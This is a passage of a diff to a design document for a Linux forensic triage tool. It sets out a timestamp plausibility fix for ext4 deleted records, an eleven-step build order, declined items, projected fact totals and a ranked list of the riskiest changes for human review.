+the earlier temporal-coverage measurement (§9.5) to report a **17.7-year span** for this artifact,
+which is not a real fact about the filesystem — it is the same class of defect this document's own
+precedent already names: *"an internal marker escaping into a column an examiner acts on"* (the
+Shimcache tab-blob defect, §7.6.2; the NTFS sparse-run sentinel, `MftDeletedCollector`). **Not
+proposed as a noise rule — hiding these 13 rows would bury a decoding gap, not resolve one, and the
+record itself (inode, mode, size, extents, recoverability) is still fully legitimate evidence; only
+the three MACB timestamp fields are suspect.** The fix mirrors the existing `Dtime` guard exactly:
+apply the same plausibility window to `Mtime`/`Atime`/`Ctime` before they reach the fact, nulling (not
+dropping the row for) whichever of the three fails it — `IsPlausibleDeletionTime` is already a generic
+uint-timestamp test despite its deletion-specific name, so this is reusing existing logic, not writing
+new logic. **What must survive:** all 324 records whose MACB fields ARE plausible, including every one
+of the ones already correctly located (`fsrecov` and any resolved path) — this only touches the raw
+timestamp columns of the 13 flagged rows, never the record's presence, its recoverability flag, or its
+extents.
+
+**9.6.2 — Noted, not chased: `LinuxAuthCollector.MaxRecords` (200,000) is a "take-first-N" cap on
+`wtmp`/`btmp`/`utmp` binary records, the same direction the shared `LinuxTextLogReader` already fixed
+for the four plain-text log readers it centralizes** (its own header comment: *"capped at
+`lines.Take(N)` (oldest N lines)... fixed here: newest lines are what triage cares about"*). Measured
+on this host, `Auth / Logons (wtmp/btmp/utmp)` is 16 rows against a 200,000-row cap — 12,500× headroom,
+so this is not live on any host this codebase has swept. Flagged for consistency with the sibling
+fix, not urgency: if this cap is ever reached on a real long-lived server's `wtmp`, it should keep the
+newest records, not the oldest, the same correction already made once in this codebase.
+
+
+### 9.7 Build order
+
+Ordered by risk, lowest first — pure-enrichment steps that a flag-only mechanism cannot use to hide
+anything come before the one step that actually classifies rows, which comes before the one step that
+touches a raw timestamp column an examiner reads directly.
+
+| Step | Target | Change | Where | Mechanism | Measured/projected win |
+|---|---|---|---|---|---|
+| 1 | `Audit Log (auditd)`, `Auth / Logons (journald)` | Add both to `ExecutionArtifacts`; add `detail` to `ExecutableFields` (`executable` already present) | `FrequencyStacker.cs` (§9.4.1) | Enrich | 3 new fields on 4,348 + 3,480 rows; cannot hide anything |
+| 2 | `Shell Command History` (Linux + macOS) | Add `command` to `ExecutableFields` | `FrequencyStacker.cs` (§9.4.2) | Enrich | 0 → up to 23 rows stamped on Linux; same fix repairs macOS |
+| 3 | `Persistence (On-Disk Catalog)`, `App Usage` (macOS) | Add both sub-artifacts to `ExecutionArtifacts`; add `app` to `ExecutableFields` | `FrequencyStacker.cs` (§9.4.3) | Enrich | No row count claimed — Phase 3 unswept. Safe now; verify on the first real Mac sweep |
+| 4 | `remote_addr`, `realtime_utc` | Two `FIELD_LABELS` entries | `field-labels.js` (§9.4.8) | Enrich (cosmetic) | Presentational only |
+| 5 | Temporal clustering | Per-page span-relative gap threshold, replacing the fixed 1h constant | `facts-table.js` (§9.4.9) | Enrich (presentational) | Restores break detection on dense pages; hides/drops/reorders nothing |
+| 6 | `Package History (dpkg/apt)` | Parse the leading `YYYY-MM-DD HH:MM:SS` token into `installed_utc` | `LinuxPackageHistoryCollector`/parser (§9.5.1) | Enrich | 0 → up to 92 rows dated |
+| 7 | `Persistence (systemd units)` | `stat()` `source_file`, add `unit_file_modified_utc` | `LinuxPersistenceCollector` (§9.5.2) | Enrich | 0 → up to 337 rows dated |
+| 8 | `Binary Integrity` | `stat()` `path`, add `modified_utc` | wherever this collector lives (§9.5.3) | Enrich | 0 → up to 122 rows dated |
+| 9 | `Podman Container` | Rename/alias `created`/`started_at`/`finished_at` to `_utc`-suffixed keys | Podman collector (§9.5.5) | Enrich | 0 → up to 15 rows dated (data already present) |
+| 10 | `Auth / Logons (journald)` — sudo rows | New `NoiseClassifier` method: hide a `sudo` row when the command is this tool's own binary/build/test harness | `NoiseClassifier.cs` (§9.1) | Classify-and-hide | 3,480 visible → 3,318 visible / 162 hidden |
+| 11 | `ext4 Journal (Deleted)` | Apply the existing `Dtime` plausibility guard to `Mtime`/`Atime`/`Ctime`; null the failing field(s), never the row | `LinuxDeletedCollector.cs` (§9.6.1) | Defect fix | 13 of 337 rows lose a bogus MACB value; 17.7-year false span corrected |
+
+**Declined or deferred, with reasons:**
+- **`noise-rules.json` "sub" scoping for Linux/macOS (§9.4.4)** — infrastructure observation, no
+  concrete rule identified this round to put there.
+- **`MetadataNoiseRules`/`ServicingArtifactFilter` wired into `ext4 Journal (Deleted)` (§9.4.5)** —
+  declined; this host's 337-row walk shows none of the Windows-shaped problem (99.97% servicing churn)
+  those mechanisms exist to solve.
+- **Shell Command History's undated-majority sort fallback (§9.5.4)** — deferred to the next round; a
+  general "what does the report do when a table is mostly undated" design question, not a one-artifact
+  patch.
+- **The full CLAUDE.md §4 column-intelligence pass across all Linux sub-artifacts (§9.5 closing)** —
+  explicitly scoped as its own round, not attempted here beyond the temporal-coverage slice.
+- **`LinuxAuthCollector.MaxRecords` take-first-N direction (§9.6.2)** — noted for consistency with the
+  already-fixed `LinuxTextLogReader` precedent, not built: 12,500× headroom on every host measured so
+  far, nothing to fix under load that has ever been observed.
+
+### 9.8 Projected totals
+
+All eleven steps replayed together against `vm-results/linux/round1-20260906T103015Z/facts.json`
+(11,570 facts, 11,459 visible, 111 hidden going into this round):
+
+| | Total facts | Visible | Hidden |
+|---|---:|---:|---:|
+| Before (start of round two) | 11,570 | 11,459 | 111 |
+| After (steps 1–11) | 11,570 | 11,297 | 273 |
+
+**Total fact count is UNCHANGED — every step this round is either enrichment (adds fields to existing
+rows, changes nothing about which rows exist) or a defect fix (corrects three timestamp fields on 13
+rows without touching the row itself), except step 10, which moves 162 rows from visible to hidden
+and drops zero.** No row is deleted anywhere in this round. This is a deliberately different shape
+from round one (which cut the exhibit by 37.6% through aggregation and hard-exclude) and from the
+Windows rounds (which cut visible rows by more than half): round two's job was column intelligence
+and one narrow, well-evidenced classification, not volume reduction, and the totals reflect that
+honestly rather than being padded with speculative filters to produce a bigger before/after number.
+
+**The three riskiest proposals, ranked for a human to check first:**
+
+1. **Step 10, the own-tool-sudo classify rule.** The only step that removes a row from default view.
+   Its exact-name match (`triage`/`triage.dll`/`ForenSight.Cli`/`ForenSight.Tests`) is deliberately
+   narrow — the same tradeoff Windows already shipped for `triage.exe` — but it is still the one place
+   in this round where a genuine attacker's command could theoretically collide with the match and be
+   hidden (never dropped) behind the toggle. Verify on the next real sweep that no non-tool sudo row
+   is caught, the same survival check §7.7/§8.10 ran for their own riskiest steps.
+2. **Step 11, the ext4 MACB plausibility guard.** Reuses `IsPlausibleDeletionTime`'s window
+   (2000-01-01 to now+1yr) for a DIFFERENT field family. `Dtime` is the deletion time, which by
+   construction happens close to "now" — an implausible `Dtime` is unambiguous. `Mtime` is a file's
+   last-content-change time, which is legitimately and commonly YEARS older than its deletion (a
+   decade-old document, restored from backup, deleted last week). The window's lower bound (2000-01-01)
+   is generous enough that this should not misfire, but this is exactly the premise a build session
+   must re-verify before shipping: confirm no genuinely old-but-real `Mtime` in this dataset (or a
+   future one) sits near that boundary before trusting the reused window unattended.
+3. **Steps 7–9, the three `stat()`-based enrichments.** Mechanically the safest class (pure field
+   addition, no filtering), but all three call `stat()` on a path the collector already opened to read
+   — confirm this adds no NEW disclosed footprint beyond what reading the file's contents already
+   causes, consistent with this codebase's "honest footprint disclosure" rule, before treating them as
+   zero-risk.
+
+Steps 1–6 are lower-risk than all of the above, in the order given: 1–4 are additions to a mechanism
+whose own docstring guarantees "nothing is hidden, dropped, or scored", and 5–6 are presentational
+changes to the report frontend that touch no `facts.json` field at all.
+
